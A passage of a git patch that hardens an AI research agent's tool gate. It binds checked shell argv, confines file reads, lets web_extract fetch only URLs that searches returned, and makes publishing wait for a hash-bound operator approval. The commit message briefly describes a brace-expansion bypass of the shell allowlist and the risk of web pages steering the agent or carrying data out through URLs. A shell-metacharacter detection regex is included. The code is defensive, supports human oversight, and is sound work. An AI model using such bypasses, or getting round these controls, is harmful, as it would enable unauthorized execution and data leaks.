@@ -1,0 +1,1583 @@
+From b28c362ffdccc13b317e7353b1eee9ee72becb3a Mon Sep 17 00:00:00 2001
+From: Claude <noreply@anthropic.com>
+Date: Mon, 21 Dec 2026 23:26:05 +0000
+Subject: [PATCH 37/37] B70: travel turns run, read, fetch and publish only
+ what was checked
+
+The travel gate checked a command with shlex and then handed the original text
+to bash, which also expands braces, globs and ~. A brace list in front of
+/python3 read as one allowed word and ran another program. The gate now binds
+the checked words, each quoted, and accepts only the system's Python.
+
+The same turn reads pages from the open web, so on it:
+- read_file and search_files work only inside the vault;
+- web_extract fetches only URLs that a search returned in the session or that
+  the operator typed;
+- publish_travel.py runs only on the turn in which the operator approves the
+  last delivered preview, for that preview's receipt with unchanged bytes, and
+  no tool may write the receipt.
+
+The product and generic routes had the search-result rule only as a rewrite
+that skipped several call shapes (a bare string, a list of objects, a batch
+with another tool, a second URL with a broken port). before_agent_tool_call now
+enforces it on all three routes.
+
+Co-Authored-By: Claude Opus 5.6 <noreply@anthropic.com>
+Claude-Session: https://claude.ai/code/session_01D8cFVLXKzxUK8R5tCBJnTP
+---
+ agent/agent_init.py                           |   3 +
+ agent/generic_research_route.py               |  11 +-
+ agent/research_contract.py                    | 178 ++++++++++++--
+ agent/research_loop.py                        |   2 +
+ agent/research_session.py                     |   3 +
+ agent/research_turn_context.py                |  12 +
+ agent/research_url_custody.py                 | 188 ++++++++++++++
+ agent/travel_approval.py                      | 231 ++++++++++++++++++
+ agent/travel_terminal_policy.py               |   6 +
+ agent/verified_tool_delivery.py               |  24 +-
+ .../agent/test_generic_research_open_ended.py |   4 +
+ tests/agent/test_generic_research_route.py    |   3 +
+ tests/agent/test_research_extract_custody.py  |  88 +++++++
+ tests/agent/test_travel_approval.py           | 183 ++++++++++++++
+ tests/agent/test_travel_custody.py            | 228 +++++++++++++++++
+ tests/agent/test_travel_route.py              |  17 +-
+ 16 files changed, 1148 insertions(+), 33 deletions(-)
+ create mode 100644 agent/research_url_custody.py
+ create mode 100644 agent/travel_approval.py
+ create mode 100644 tests/agent/test_research_extract_custody.py
+ create mode 100644 tests/agent/test_travel_approval.py
+ create mode 100644 tests/agent/test_travel_custody.py
+
+diff --git a/agent/agent_init.py b/agent/agent_init.py
+index 8429b69..3c60040 100644
+--- a/agent/agent_init.py
++++ b/agent/agent_init.py
+@@ -673,6 +673,9 @@ def _init_turn_state(agent, run_budget_seconds):
+     agent._travel_publication_route_turn_id = None
+     agent._travel_publication_route_session_latched = False
+     agent._travel_publication_route_session_id = None
++    agent._travel_publication_approval_turn_id = None
++    agent._travel_delivered_preview = None
++    agent._research_url_custody = None
+     agent._product_research_route_turn_id = None
+     agent._product_research_initial_turn_id = None
+     agent._product_research_restart_resume_turn_id = None
+diff --git a/agent/generic_research_route.py b/agent/generic_research_route.py
+index 3aa30e8..5c04c04 100644
+--- a/agent/generic_research_route.py
++++ b/agent/generic_research_route.py
+@@ -839,8 +839,12 @@ def generic_research_tool_reason(
+             agent._generic_research_search_call_count = count + 1
+         return None
+     if tool_name == "web_extract":
+-        requested = args.get("urls") if isinstance(args, Mapping) else None
+-        if not isinstance(requested, list) or not requested:
++        from agent.research_url_custody import (
++            extract_url_reason,
++            requested_extract_urls,
++        )
++
++        if not requested_extract_urls(args):
+             return (
+                 "Generic research extraction requires at least one distinct "
+                 "exact HTTPS URL returned by web_search in the current turn. "
+@@ -864,6 +868,9 @@ def generic_research_tool_reason(
+                     "Write the brief from the sources you have already receipted, and "
+                     "state explicitly any part of the question they do not support."
+                 )
++            url_reason = extract_url_reason(agent, args, session_wide=False)
++            if url_reason is not None:
++                return url_reason
+             agent._generic_research_extract_call_count = count + 1
+         return None
+     if tool_name == "terminal":
+diff --git a/agent/research_contract.py b/agent/research_contract.py
+index 8640425..2f83ade 100644
+--- a/agent/research_contract.py
++++ b/agent/research_contract.py
+@@ -249,6 +249,7 @@ _TRAVEL_VAULT_MUTATION_RE = re.compile(
+ # several words, and another program, to the shell that runs it.
+ _TRAVEL_SHELL_CONTROL_RE = re.compile(r"&&|\|\||[;&|<>`$]|\r|\n")
+ _TRAVEL_READ_ONLY_COMMANDS = frozenset({"ls", "pwd", "sha256sum", "stat"})
++_TRAVEL_CONTROLLER_ONLY_FILES = frozenset({"publication-receipt.json", "publication-result.json"})
+ _TRAVEL_ROUTE_RESERVATION_LOCK = threading.RLock()
+ # One broad wave (~4 queries) plus one direct-official lookup per venue for the
+ # 8-per-category target (16 for attractions and dining) plus a short deficit
+@@ -476,10 +477,22 @@ def _travel_controller_result_failed(result: Any, failed: bool) -> bool:
+     )
+ 
+ 
+-def _travel_route_terminal_command_reason(
++def _travel_interpreter(value: str) -> bool:
++    """A Python found on PATH, or a known system path. Never a path that only ends in /python3."""
++
++    return value in {"python", "python3", "/usr/bin/python3", "/usr/local/bin/python3", sys.executable}
++
++
++def _travel_route_terminal_argv(
+     args: Mapping[str, Any] | None,
+-) -> str | None:
+-    """Allow only the controlled pipeline and genuinely read-only diagnostics."""
++) -> tuple[str | None, list[str]]:
++    """Allow only the controlled pipeline and genuinely read-only diagnostics.
++
++    Returns ``(rejection reason, argv)``. The argv is what was checked. The
++    terminal tool hands a string to a shell, and a shell expands more than
++    ``shlex`` does (braces, globs, ``~``), so the caller must run
++    ``shlex.join(argv)`` and never the command as the model wrote it.
++    """
+ 
+     message = (
+         "Verified travel sessions allow terminal only for the exact travel "
+@@ -489,7 +502,7 @@ def _travel_route_terminal_command_reason(
+         "and manual evidence/review scripts are blocked."
+     )
+     if not isinstance(args, Mapping):
+-        return message
++        return message, []
+     command = args.get("command")
+     if (
+         not isinstance(command, str)
+@@ -497,20 +510,22 @@ def _travel_route_terminal_command_reason(
+         or bool(args.get("background"))
+         or _TRAVEL_SHELL_CONTROL_RE.search(command)
+     ):
+-        return message
++        return message, []
+     try:
+         tokens = shlex.split(command, posix=True)
+     except ValueError:
+-        return message
++        return message, []
+     if not tokens:
+-        return message
++        return message, []
+     executable = Path(tokens[0]).name
+     if executable in _TRAVEL_READ_ONLY_COMMANDS:
+         # Only the bare command, found on PATH: a path that merely ends in /ls
+         # names whatever program sits there.
+-        return None if tokens[0] == executable else message
+-    if executable not in {"python", "python3"} or len(tokens) < 2:
+-        return message
++        if tokens[0] != executable:
++            return message, []
++        return None, [executable, *map(_expand_leading_home, tokens[1:])]
++    if not _travel_interpreter(tokens[0]) or len(tokens) < 2:
++        return message, []
+ 
+     if tokens[1:3] == ["-m", TRAVEL_RUNNER_MODULE]:
+         if (
+@@ -522,19 +537,19 @@ def _travel_route_terminal_command_reason(
+                 f"{message} The domain runner accepts exactly one absolute "
+                 "schema-version-1 request JSON path under the resolved vault's "
+                 "raw/travel directory."
+-            )
+-        return None
++            ), []
++        return None, [*tokens[:3], _expand_leading_home(tokens[3])]
+ 
+     supplied_script = Path(tokens[1]).expanduser()
+     if not supplied_script.is_absolute():
+-        return message
++        return message, []
+     allowed_scripts = _travel_script_allowlist()
+     expected_script = allowed_scripts.get(supplied_script.name)
+     try:
+         if expected_script is None or supplied_script.resolve() != expected_script:
+-            return message
++            return message, []
+     except (OSError, RuntimeError):
+-        return message
++        return message, []
+ 
+     script_name = supplied_script.name
+     if script_name == "run_hermes_travel_pipeline.py":
+@@ -544,9 +559,9 @@ def _travel_route_terminal_command_reason(
+             return (
+                 f"{message} The controller manifest and run directory must be "
+                 "absolute paths under the resolved vault's raw/travel directory."
+-            )
++            ), []
+         if "--prepare-only" in tokens[4:]:
+-            return f"{message} Production-routed runs may not use --prepare-only."
++            return f"{message} Production-routed runs may not use --prepare-only.", []
+         option_tokens = tokens[4:]
+         index = 0
+         while index < len(option_tokens):
+@@ -555,13 +570,13 @@ def _travel_route_terminal_command_reason(
+                 index += 1
+                 continue
+             if option not in {"--max-turns", "--timeout", "--min-included"}:
+-                return f"{message} Unsupported controller option: {option!r}."
++                return f"{message} Unsupported controller option: {option!r}.", []
+             if index + 1 >= len(option_tokens):
+-                return f"{message} Controller option {option!r} needs a value."
++                return f"{message} Controller option {option!r} needs a value.", []
+             try:
+                 value = int(option_tokens[index + 1])
+             except ValueError:
+-                return f"{message} Controller option {option!r} must be an integer."
++                return f"{message} Controller option {option!r} must be an integer.", []
+             limits = {
+                 "--max-turns": (1, 4),
+                 "--timeout": (1, 600),
+@@ -572,7 +587,7 @@ def _travel_route_terminal_command_reason(
+                 return (
+                     f"{message} Controller option {option!r} must remain between "
+                     f"{lower} and {upper}."
+-                )
++                ), []
+             index += 2
+     elif script_name == "publish_travel.py":
+         if (
+@@ -583,7 +598,57 @@ def _travel_route_terminal_command_reason(
+             return (
+                 f"{message} The publisher accepts exactly one absolute "
+                 "raw/travel/.../publication-receipt.json path."
+-            )
++            ), []
++    return None, [tokens[0], str(expected_script), *map(_expand_leading_home, tokens[2:])]
++
++
++def _expand_leading_home(value: str) -> str:
++    """Expand ``~/`` here, because the quoted argv no longer lets the shell do it."""
++
++    return str(Path(value).expanduser()) if value == "~" or value.startswith("~/") else value
++
++
++def _travel_route_terminal_command_reason(
++    args: Mapping[str, Any] | None,
++) -> str | None:
++    return _travel_route_terminal_argv(args)[0]
++
++
++def _travel_vault_root() -> Path:
++    vault = os.environ.get("OBSIDIAN_VAULT_PATH") or LOCAL_DEFAULT_OBSIDIAN_VAULT
++    return Path(vault).expanduser().resolve()
++
++
++def _travel_route_read_reason(tool_name: str, args: Any) -> str | None:
++    """Confine ``read_file`` and ``search_files`` to the vault.
++
++    This session also reads pages from the open web, so a page must not be able
++    to steer it to the gateway's own files. On admission the resolved path
++    replaces the requested one.
++    """
++
++    message = (
++        f"Verified travel sessions may use {tool_name} only inside the resolved "
++        "vault. Give an absolute path under it, and use skill_view for skill files."
++    )
++    if not isinstance(args, dict):
++        return message
++    try:
++        root = _travel_vault_root()
++        value = args.get("path")
++        if tool_name == "search_files" and value in {None, "", "."}:
++            args["path"] = str(root)
++            return None
++        if not isinstance(value, str) or not value.strip():
++            return message
++        candidate = Path(value).expanduser()
++        if not candidate.is_absolute():
++            return message
++        resolved = candidate.resolve()
++        resolved.relative_to(root)
++    except (OSError, RuntimeError, TypeError, ValueError):
++        return message
++    args["path"] = str(resolved)
+     return None
+ 
+ 
+@@ -618,7 +683,12 @@ def _travel_route_file_write_reason(
+     args: Mapping[str, Any] | None,
+ ) -> str | None:
+     if isinstance(args, Mapping) and _absolute_path_under_travel_raw(args.get("path")):
+-        return None
++        if Path(args["path"]).expanduser().resolve().name.casefold() not in _TRAVEL_CONTROLLER_ONLY_FILES:
++            return None
++        return (
++            "The travel controller and publisher write publication-receipt.json and "
++            "publication-result.json. No other tool may create or change them."
++        )
+     return (
+         "Verified travel sessions may use write_file only with an absolute path "
+         "inside the resolved vault's raw/travel directory. Canonical pages are "
+@@ -5146,6 +5216,7 @@ def before_agent_tool_call(
+         generic_research_source_budget_rejection,
+         generic_research_tool_reason,
+     )
++    from agent.research_url_custody import extract_url_reason
+ 
+     travel_route_active = travel_publication_route_active(agent)
+     if travel_route_active:
+@@ -5226,7 +5297,9 @@ def before_agent_tool_call(
+                     executed=False,
+                 )
+         if tool_name == "terminal":
+-            command_reason = _travel_route_terminal_command_reason(args)
++            command_reason, travel_argv = _travel_route_terminal_argv(args)
++            if command_reason is None and not isinstance(args, dict):
++                command_reason = "The terminal arguments were not mutable, so the checked command could not be bound."
+             if command_reason is not None:
+                 return ResearchContractDecision(
+                     "travel_publication_terminal_forbidden",
+@@ -5236,6 +5309,22 @@ def before_agent_tool_call(
+                     retryable=False,
+                     executed=False,
+                 )
++            # Bind the checked argv: every word is quoted, so the shell runs what
++            # was admitted here and nothing else.
++            args["command"] = shlex.join(travel_argv)
++            if Path(travel_argv[1] if len(travel_argv) > 1 else "").name == "publish_travel.py":
++                from agent.travel_approval import travel_publish_reason
++
++                publish_reason = travel_publish_reason(agent, travel_argv[2])
++                if publish_reason is not None:
++                    return ResearchContractDecision(
++                        "travel_publication_not_approved",
++                        publish_reason,
++                        terminal_failure=False,
++                        status="rejected",
++                        retryable=False,
++                        executed=False,
++                    )
+             if _travel_route_is_controller_call(args):
+                 # Discovery often stopped with half the search budget unused and
+                 # a thin manifest (2026-10-08 Savannah: 12 of 24 searches, 7
+@@ -5333,6 +5422,28 @@ def before_agent_tool_call(
+                     retryable=False,
+                     executed=False,
+                 )
++        if tool_name in {"read_file", "search_files"}:
++            read_reason = _travel_route_read_reason(tool_name, args)
++            if read_reason is not None:
++                return ResearchContractDecision(
++                    "travel_publication_read_forbidden",
++                    read_reason,
++                    terminal_failure=False,
++                    status="rejected",
++                    retryable=True,
++                    executed=False,
++                )
++        if tool_name == "web_extract":
++            extract_reason = extract_url_reason(agent, args, session_wide=True)
++            if extract_reason is not None:
++                return ResearchContractDecision(
++                    "travel_publication_extract_url_forbidden",
++                    extract_reason,
++                    terminal_failure=False,
++                    status="rejected",
++                    retryable=True,
++                    executed=False,
++                )
+         if tool_name == "write_file":
+             write_reason = _travel_route_file_write_reason(args)
+             if write_reason is not None:
+@@ -5359,6 +5470,17 @@ def before_agent_tool_call(
+                 retryable=False,
+                 executed=False,
+             )
++        if tool_name == "web_extract":
++            extract_reason = extract_url_reason(agent, args, session_wide=False)
++            if extract_reason is not None:
++                return ResearchContractDecision(
++                    "product_research_extract_url_forbidden",
++                    extract_reason,
++                    terminal_failure=False,
++                    status="rejected",
++                    retryable=True,
++                    executed=False,
++                )
+         if tool_name == "terminal":
+             command_reason = product_research_terminal_reason(agent, args)
+             if command_reason is not None:
+@@ -5795,6 +5917,14 @@ def observe_agent_tool_result(
+     failed: bool,
+     tool_call_id: str | None = None,
+ ) -> Any:
++    if tool_name == "web_search":
++        # web_extract is admitted only for these addresses (see before_agent_tool_call).
++        try:
++            from agent.research_url_custody import record_search_result
++
++            record_search_result(agent, result)
++        except Exception as exc:
++            logging.warning("search result URLs were not recorded: %s", exc)
+     # Travel discovery is a parent-owned route rather than a contracted child,
+     # so its search failures do not pass through ResearchContractController.
+     # Promote the same structured terminal outcome to the turn-level halt latch
+diff --git a/agent/research_loop.py b/agent/research_loop.py
+index 3c0a735..d64eea4 100644
+--- a/agent/research_loop.py
++++ b/agent/research_loop.py
+@@ -451,6 +451,8 @@ def after_research_tools(agent, s):
+             agent._safe_print(f'\n{s.final_response}\n')
+         return 'break'
+     if _travel_approval_delivery is not None:
++        from agent.travel_approval import record_delivered_travel_preview
++        record_delivered_travel_preview(agent, s.assistant_message.tool_calls, _current_tool_results)
+         s.final_response, _travel_failed = _travel_approval_delivery
+         s.failed = _travel_failed
+         s._turn_exit_reason = 'travel_research_approval_delivery'
+diff --git a/agent/research_session.py b/agent/research_session.py
+index 867d00f..7602f07 100644
+--- a/agent/research_session.py
++++ b/agent/research_session.py
+@@ -37,6 +37,9 @@ def reset_research_session(agent):
+     agent._travel_publication_route_turn_id = None
+     agent._travel_publication_route_session_latched = False
+     agent._travel_publication_route_session_id = None
++    agent._travel_publication_approval_turn_id = None
++    agent._travel_delivered_preview = None
++    agent._research_url_custody = None
+     agent._product_research_route_turn_id = None
+     agent._product_research_initial_turn_id = None
+     agent._product_research_restart_resume_turn_id = None
+diff --git a/agent/research_turn_context.py b/agent/research_turn_context.py
+index 2bc1bce..7675b38 100644
+--- a/agent/research_turn_context.py
++++ b/agent/research_turn_context.py
+@@ -32,6 +32,7 @@ def admit_research_context(agent, user_message, persist_user_message, conversati
+     agent._parallel_research_retry_block_turn_id = None
+     agent._parallel_research_wave_conflict_turn_id = None
+     agent._travel_publication_route_turn_id = None
++    agent._travel_publication_approval_turn_id = None
+     agent._product_research_route_turn_id = None
+     agent._product_research_initial_turn_id = None
+     agent._product_research_operator_prompt = ""
+@@ -157,7 +158,18 @@ def admit_research_context(agent, user_message, persist_user_message, conversati
+             )
+         )
+         if travel_session_active:
++            from agent.research_url_custody import (
++                record_history_searches,
++                record_operator_urls,
++            )
++            from agent.travel_approval import arm_travel_publication_approval
++
+             agent._travel_publication_route_turn_id = turn_id
++            record_history_searches(agent, conversation_history)
++            record_operator_urls(agent, route_message)
++            arm_travel_publication_approval(
++                agent, route_message, conversation_history, turn_id
++            )
+         if product_session_active:
+             agent._product_research_route_turn_id = turn_id
+         if product_route_requested:
+diff --git a/agent/research_url_custody.py b/agent/research_url_custody.py
+new file mode 100644
+index 0000000..06a9f6b
+--- /dev/null
++++ b/agent/research_url_custody.py
+@@ -0,0 +1,188 @@
++"""Search-result custody for ``web_extract`` on the controller-owned routes.
++
++A fetch carries data out: the path and query of a URL can hold anything the
++model can see. On the travel, product and generic research routes ``web_extract``
++is therefore admitted only for URLs that a search returned (and, on travel, URLs
++the operator typed). The address that is fetched is the recorded one, not the
++model's copy of it.
++
++``before_agent_tool_call`` is the enforcing point. The rewrites that run earlier
++in the research loop only save a wasted call.
++"""
++
++from __future__ import annotations
++
++from collections.abc import Mapping
++import json
++import re
++import threading
++from typing import Any
++from urllib.parse import urlsplit, urlunsplit
++
++_LOCK = threading.RLock()
++_MAX_URL_CHARS = 4096
++_OPERATOR_URL_RE = re.compile(r"https?://[^\s<>\]\[)('\"`]+", re.IGNORECASE)
++
++
++def canonical_web_url(value: Any) -> str:
++    """Comparison key for one http(s) URL, or "" when it is not a plain one."""
++
++    if not isinstance(value, str) or not value or len(value) > _MAX_URL_CHARS:
++        return ""
++    if any(ord(char) <= 32 or char == "\\" for char in value):
++        return ""
++    try:
++        parts = urlsplit(value)
++        port = parts.port
++        host = (parts.hostname or "").casefold()
++        username, password = parts.username, parts.password
++    except ValueError:
++        return ""
++    scheme = parts.scheme.casefold()
++    if scheme not in {"http", "https"} or not host or username is not None or password is not None:
++        return ""
++    if ":" in host:
++        host = f"[{host}]"
++    default_port = 443 if scheme == "https" else 80
++    netloc = host if port in {None, default_port} else f"{host}:{port}"
++    path = parts.path or "/"
++    if path != "/":
++        path = path.rstrip("/") or "/"
++    return urlunsplit((scheme, netloc, path, parts.query, ""))
++
++
++def _entries(agent: Any) -> dict[str, tuple[str, str]]:
++    """Recorded URLs of this session: canonical form -> (address, turn id)."""
++
++    session_id = str(getattr(agent, "session_id", "") or "")
++    state = getattr(agent, "_research_url_custody", None)
++    if not isinstance(state, dict) or state.get("session_id") != session_id:
++        # Compression can move a running turn to a new session id. That turn keeps
++        # its results; nothing else crosses from one session to another.
++        turn_id = getattr(agent, "_current_turn_id", None)
++        previous = state["entries"] if isinstance(state, dict) else {}
++        kept = {key: value for key, value in previous.items() if turn_id and value[1] == turn_id}
++        state = {"session_id": session_id, "entries": kept}
++        agent._research_url_custody = state
++    return state["entries"]
++
++
++def _record(agent: Any, urls: list[Any]) -> None:
++    turn_id = str(getattr(agent, "_current_turn_id", "") or "")
++    with _LOCK:
++        entries = _entries(agent)
++        for value in urls:
++            canonical = canonical_web_url(value)
++            if canonical:
++                address = urlunsplit((*urlsplit(value)[:4], ""))
++                entries[canonical] = (address, turn_id)
++
++
++def search_result_urls(result: Any) -> list[Any]:
++    """The result addresses of one ``web_search`` payload."""
++
++    from agent.generic_research_route import _payload
++
++    payload = result if isinstance(result, Mapping) else _payload(result)
++    data = payload.get("data") if isinstance(payload, Mapping) else None
++    web = data.get("web") if isinstance(data, Mapping) else None
++    if not isinstance(web, list):
++        return []
++    return [item.get("url") for item in web if isinstance(item, Mapping)]
++
++
++def record_search_result(agent: Any, result: Any) -> None:
++    """Record what a dispatched search of the current turn returned."""
++
++    _record(agent, search_result_urls(result))
++
++
++def record_operator_urls(agent: Any, message: Any) -> None:
++    """Record addresses the operator typed. Used by the travel route only."""
++
++    if isinstance(message, str):
++        _record(agent, [url.rstrip(".,;:!?") for url in _OPERATOR_URL_RE.findall(message)])
++
++
++def record_history_searches(agent: Any, conversation_history: Any) -> None:
++    """Recover the session's search results after a restart (travel route)."""
++
++    if not isinstance(conversation_history, (list, tuple)):
++        return
++    for message in conversation_history:
++        if (
++            isinstance(message, Mapping)
++            and message.get("role") == "tool"
++            and (message.get("name") or message.get("tool_name")) == "web_search"
++        ):
++            _record(agent, search_result_urls(message.get("content")))
++
++
++def requested_extract_urls(args: Any) -> list[str] | None:
++    """The requested addresses in every shape ``web_extract`` would accept."""
++
++    value = args.get("urls") if isinstance(args, Mapping) else None
++    if isinstance(value, str):
++        text = value.strip()
++        try:
++            value = json.loads(text) if text[:1] in {"[", "{", '"'} else text
++        except ValueError:
++            value = text
++    if isinstance(value, (str, Mapping)):
++        value = [value]
++    if not isinstance(value, list):
++        return None
++    urls: list[str] = []
++    for item in value:
++        if isinstance(item, Mapping):
++            item = item.get("url")
++        if not isinstance(item, str):
++            return None
++        urls.append(item.strip())
++    return urls
++
++
++def extract_url_reason(agent: Any, args: Any, *, session_wide: bool) -> str | None:
++    """Reject an extraction of any address that no search returned.
++
++    On admission ``args["urls"]`` holds the recorded addresses as a plain list.
++    ``session_wide`` accepts results of earlier turns of the session, which the
++    travel route reuses on a continuation; otherwise only this turn counts.
++    """
++
++    message = (
++        "web_extract is limited to exact URLs that web_search returned "
++        + ("in this session. " if session_wide else "in the current turn. ")
++        + "No network request was sent. Copy a URL from a search result, or "
++        "search for the page first; do not write or change a URL yourself."
++    )
++    requested = requested_extract_urls(args)
++    if not isinstance(args, dict) or not requested:
++        return message
++    turn_id = str(getattr(agent, "_current_turn_id", "") or "")
++    admitted: list[str] = []
++    with _LOCK:
++        entries = dict(_entries(agent))
++    for url in requested:
++        canonical = canonical_web_url(url)
++        address, seen_turn = entries.get(canonical, ("", ""))
++        if not canonical or not address or not (session_wide or seen_turn == turn_id):
++            return message
++        # The canonical form is what the receipts compare, so a caller that
++        # already sends it keeps it.
++        chosen = canonical if url == canonical else address
++        if chosen not in admitted:
++            admitted.append(chosen)
++    args["urls"] = admitted
++    return None
++
++
++__all__ = [
++    "canonical_web_url",
++    "extract_url_reason",
++    "record_history_searches",
++    "record_operator_urls",
++    "record_search_result",
++    "requested_extract_urls",
++    "search_result_urls",
++]
+diff --git a/agent/travel_approval.py b/agent/travel_approval.py
+new file mode 100644
+index 0000000..df1ace7
+--- /dev/null
++++ b/agent/travel_approval.py
+@@ -0,0 +1,231 @@
++"""Operator approval of one delivered travel preview.
++
++The controller ends its turn with a hash-bound preview that asks the operator to
++approve publication. ``publish_travel.py`` is admitted only on the turn that
++carries that approval, and only for the receipt of the last delivered preview
++with the bytes it had when the preview was delivered.
++"""
++
++from __future__ import annotations
++
++from collections.abc import Mapping, Sequence
++from dataclasses import dataclass
++import hashlib
++import json
++from pathlib import Path
++import re
++from typing import Any
++
++RECEIPT_NAME = "publication-receipt.json"
++_MAX_RECEIPT_BYTES = 16 * 1024 * 1024
++
++_AFFIRMATION = r"(?:yes|yep|yeah|ok|okay|sure|approved?|go\s+ahead)"
++_BARE_APPROVAL_RE = re.compile(
++    rf"^(?:{_AFFIRMATION}(?:[,!. ]+(?:please|go\s+ahead|do\s+it))?|i\s+approve(?:\s+it)?)[.! ]*$",
++    re.IGNORECASE,
++)
++_PUBLISH_APPROVAL_RE = re.compile(
++    rf"^(?:{_AFFIRMATION}[,!. ]+)?(?:and\s+)?"
++    r"(?:(?:please\s+)?(?:publish|approve)|let(?:'|’)s\s+publish|you\s+(?:can|may)\s+publish)"
++    r"(?:\s+(?:it|this|(?:the|this)\s+(?:page|draft|research|guide|receipt)))?"
++    r"(?:[, ]+(?:please|now|thanks))?[.! ]*$",
++    re.IGNORECASE,
++)
++_RERUN_NOTE_RE = re.compile(
++    r"^TRAVEL_RESEARCH_RUNNER_NOTE run_dir .+ was not empty; this run uses the new directory (?P<run_dir>/.+)$"
++)
++
++
++@dataclass(frozen=True)
++class DeliveredTravelPreview:
++    """The receipt behind one delivered preview, and what the operator saw."""
++
++    session_id: str
++    text: str
++    receipt_path: str
++    receipt_sha256: str
++
++
++def travel_publication_approval_requested(message: Any, *, follows_preview: bool) -> bool:
++    """Whether the whole message is an approval.
++
++    "Yes" answers the last thing the operator was asked, so on its own it counts
++    only right after the preview. "Publish it" says what it approves.
++    """
++
++    if not isinstance(message, str):
++        return False
++    text = " ".join(message.split())
++    if _PUBLISH_APPROVAL_RE.fullmatch(text):
++        return True
++    return bool(follows_preview and _BARE_APPROVAL_RE.fullmatch(text))
++
++
++def _receipt_sha256(path: Path) -> str | None:
++    try:
++        if not path.is_file() or path.stat().st_size > _MAX_RECEIPT_BYTES:
++            return None
++        return hashlib.sha256(path.read_bytes()).hexdigest()
++    except OSError:
++        return None
++
++
++def _delivery_receipt(
++    tool_calls: Sequence[Any], tool_results: Sequence[Mapping[str, Any]]
++) -> tuple[str, Path, str] | None:
++    """(preview text, receipt path, printed receipt digest) of a delivery batch."""
++
++    from agent.research_contract import _absolute_path_under_travel_raw
++    from agent.verified_tool_delivery import (
++        TRAVEL_RESEARCH_RUNNER_MODULE,
++        _tool_call_id,
++        _tool_result_for,
++        _travel_controller_invocation,
++        travel_ready_receipt_sha256,
++        travel_research_approval_delivery,
++    )
++
++    delivery = travel_research_approval_delivery(tool_calls, tool_results)
++    invocation = _travel_controller_invocation(tool_calls)
++    if delivery is None or invocation is None:
++        return None
++    call, _arguments, tokens = invocation
++    result = _tool_result_for(_tool_call_id(call), tool_results) or {}
++    try:
++        output = str(json.loads(str(result.get("content") or ""))["output"])
++        if tokens[1:3] == ["-m", TRAVEL_RESEARCH_RUNNER_MODULE]:
++            # The runner prints this first when it had to pick a new directory.
++            moved = _RERUN_NOTE_RE.fullmatch(output.partition("\n")[0].rstrip("\r"))
++            run_dir = (
++                moved.group("run_dir")
++                if moved
++                else json.loads(Path(tokens[3]).read_text(encoding="utf-8"))["run_dir"]
++            )
++        else:
++            run_dir = tokens[3]
++        receipt = Path(str(run_dir)).expanduser() / RECEIPT_NAME
++        if not _absolute_path_under_travel_raw(str(receipt)):
++            return None
++        return delivery[0], receipt.resolve(), travel_ready_receipt_sha256(output) or ""
++    except (KeyError, OSError, RuntimeError, TypeError, ValueError):
++        return None
++
++
++def record_delivered_travel_preview(
++    agent: Any, tool_calls: Sequence[Any], tool_results: Sequence[Mapping[str, Any]]
++) -> None:
++    """Remember which receipt bytes the preview being delivered stands for."""
++
++    agent._travel_delivered_preview = None
++    found = _delivery_receipt(tool_calls, tool_results)
++    digest = _receipt_sha256(found[1]) if found is not None else None
++    if found is not None and digest is not None:
++        agent._travel_delivered_preview = DeliveredTravelPreview(
++            str(getattr(agent, "session_id", "") or ""), found[0], str(found[1]), digest
++        )
++
++
++def _preview_from_history(agent: Any, history: Any) -> DeliveredTravelPreview | None:
++    """Recover the last preview from the transcript after a gateway restart.
++
++    The bytes seen at delivery are gone, so the digest the controller printed has
++    to be the SHA-256 of the receipt file. If it is not, publication is refused
++    and the operator can ask for a new run.
++    """
++
++    if not isinstance(history, (list, tuple)):
++        return None
++    for index in range(len(history) - 1, -1, -1):
++        message = history[index]
++        if not isinstance(message, Mapping) or message.get("role") != "assistant":
++            continue
++        calls = message.get("tool_calls")
++        if not isinstance(calls, (list, tuple)) or not calls:
++            continue
++        results = []
++        for follower in history[index + 1 :]:
++            if not isinstance(follower, Mapping) or follower.get("role") != "tool":
++                break
++            results.append(follower)
++        found = _delivery_receipt(calls, results)
++        if found is not None and found[2]:
++            return DeliveredTravelPreview(
++                str(getattr(agent, "session_id", "") or ""), found[0], str(found[1]), found[2]
++            )
++    return None
++
++
++def _last_assistant_text(history: Any) -> str:
++    if isinstance(history, (list, tuple)):
++        for message in reversed(history):
++            if isinstance(message, Mapping) and message.get("role") == "assistant":
++                content = message.get("content")
++                return content.strip() if isinstance(content, str) else ""
++    return ""
++
++
++def arm_travel_publication_approval(
++    agent: Any, message: Any, conversation_history: Any, turn_id: str
++) -> bool:
++    """Arm this turn when the operator approves the last delivered preview."""
++
++    agent._travel_publication_approval_turn_id = None
++    preview = getattr(agent, "_travel_delivered_preview", None)
++    if (
++        not isinstance(preview, DeliveredTravelPreview)
++        or preview.session_id != str(getattr(agent, "session_id", "") or "")
++    ):
++        preview = _preview_from_history(agent, conversation_history)
++        agent._travel_delivered_preview = preview
++    if preview is None:
++        return False
++    follows_preview = _last_assistant_text(conversation_history) == preview.text.strip()
++    if not travel_publication_approval_requested(message, follows_preview=follows_preview):
++        return False
++    agent._travel_publication_approval_turn_id = turn_id
++    return True
++
++
++def travel_publish_reason(agent: Any, receipt: Any) -> str | None:
++    """Reject the publisher unless this turn approved exactly this receipt."""
++
++    turn_id = getattr(agent, "_current_turn_id", None)
++    preview = getattr(agent, "_travel_delivered_preview", None)
++    if (
++        not isinstance(turn_id, str)
++        or not turn_id
++        or getattr(agent, "_travel_publication_approval_turn_id", None) != turn_id
++        or not isinstance(preview, DeliveredTravelPreview)
++    ):
++        return (
++            "publish_travel.py runs only on the turn in which the operator approves "
++            "the last delivered travel preview, with a message that says nothing else, "
++            "such as `yes` or `publish it`. Nothing was published. Ask for that "
++            "approval, or run the controller first when there is no preview yet."
++        )
++    try:
++        requested = str(Path(str(receipt)).expanduser().resolve())
++    except (OSError, RuntimeError, ValueError):
++        requested = ""
++    if requested != preview.receipt_path:
++        return (
++            "The operator approved a different receipt. Nothing was published. The "
++            f"approved preview's receipt is {preview.receipt_path}."
++        )
++    if _receipt_sha256(Path(preview.receipt_path)) != preview.receipt_sha256:
++        return (
++            "The approved receipt is missing or changed after its preview was "
++            "delivered. Nothing was published. Run the controller again for a new "
++            "preview."
++        )
++    return None
++
++
++__all__ = [
++    "RECEIPT_NAME",
++    "DeliveredTravelPreview",
++    "arm_travel_publication_approval",
++    "record_delivered_travel_preview",
++    "travel_publication_approval_requested",
++    "travel_publish_reason",
++]
+diff --git a/agent/travel_terminal_policy.py b/agent/travel_terminal_policy.py
+index 43b292b..8b8e439 100644
+--- a/agent/travel_terminal_policy.py
++++ b/agent/travel_terminal_policy.py
